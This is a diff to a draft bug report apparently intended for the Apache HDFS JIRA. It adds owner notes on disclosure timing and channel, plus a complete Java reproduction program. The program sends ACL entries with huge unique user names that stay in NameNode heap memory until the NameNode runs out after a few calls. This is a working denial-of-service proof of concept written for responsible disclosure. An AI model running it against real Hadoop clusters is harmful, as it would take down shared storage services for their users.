@@ -2,6 +2,14 @@
 
 ## Notes for the owner (not part of the report)
 
+- **Owner review 2026-12-12 (O2):** stays in the public first wave (the retention after `removeAcl` and delete carries
+  it despite the weak documented bound). Added a ~40-line reproduction with the standard `FileSystem.setAcl` API
+  (rewritten from the case `harness/AclNames.java`; same entry counts and name length, compiles against the 3.4.2
+  client jars, not re-run in this form). Settled as suggested: Kerberos not run (by code, stated); WebHDFS `dr.who`
+  route left out; restart/exit sentence kept (2 GiB only, stated); name length kept; no latency number. Account line
+  ("without the real name") waits on the JIRA real-name decision (`FIRST-WAVE.md`). On the day of sending: re-check
+  trunk; convert to JIRA markup.
+
 - **Channel and address / JIRA project:** public Apache JIRA, project **HDFS** (issues.apache.org/jira), `Bug`, from the
   account without the real name. Not a `security@` case: with Kerberos on, the trigger needs an authenticated principal
   (see P below), so the "no credentials with security on" stop rule of `BRIEF-public-1b.md` does not apply.
@@ -103,4 +111,47 @@ drop unreferenced names (untested).
 removed the WebHDFS user-name length limit and asked for "a reasonable limit", never added. HDFS-16798/HDFS-16933 fixed the
 table's counter, not its growth. HDFS-7447/HDFS-15248 concern the entry count.
 
-A reproduction program is available on request.
+*Reproduction program.* Standard client API, run as a non-superuser against a directory it owns (e.g. its home
+directory) on a NameNode with `HADOOP_HEAPSIZE_MAX=2g` (about 17 calls) or the default heap (about 300 calls):
+
+```java
+import java.net.URI;
+import java.util.ArrayList;
+import java.util.Arrays;
+import java.util.List;
+import org.apache.hadoop.conf.Configuration;
+import org.apache.hadoop.fs.FileSystem;
+import org.apache.hadoop.fs.Path;
+import org.apache.hadoop.fs.permission.*;
+
+public class LongAclNames {
+  public static void main(String[] args) throws Exception {
+    FileSystem fs = FileSystem.get(new URI(args[0]), new Configuration());   // e.g. hdfs://namenode:8020
+    Path dir = new Path(args[1]);                                            // a directory the user owns
+    int calls = Integer.parseInt(args[2]);
+    char[] fill = new char[786_432];
+    Arrays.fill(fill, 'x');
+    for (int n = 0; n < calls; n++) {
+      List<AclEntry> spec = new ArrayList<>();
+      for (AclEntryScope scope : AclEntryScope.values()) {                  // ACCESS and DEFAULT
+        spec.add(entry(scope, AclEntryType.USER, null, FsAction.ALL));
+        for (int j = 0; j < 28; j++) {                                       // 28 named entries per scope
+          String prefix = String.format("m%06d%s%02d", n, scope.name().charAt(0), j);
+          System.arraycopy(prefix.toCharArray(), 0, fill, 0, prefix.length());
+          spec.add(entry(scope, AclEntryType.USER, new String(fill), FsAction.READ_EXECUTE));  // fresh 786,432-char name
+        }
+        spec.add(entry(scope, AclEntryType.GROUP, null, FsAction.READ_EXECUTE));
+        spec.add(entry(scope, AclEntryType.OTHER, null, FsAction.READ_EXECUTE));
+      }
+      fs.setAcl(dir, spec);                                                  // accepted: 32 + 32 entries
+    }
+    fs.removeAcl(dir);                                                       // the names stay in the NameNode heap
+  }
+
+  static AclEntry entry(AclEntryScope s, AclEntryType t, String name, FsAction p) {
+    AclEntry.Builder b = new AclEntry.Builder().setScope(s).setType(t).setPermission(p);
+    if (name != null) b.setName(name);
+    return b.build();
+  }
+}
+```
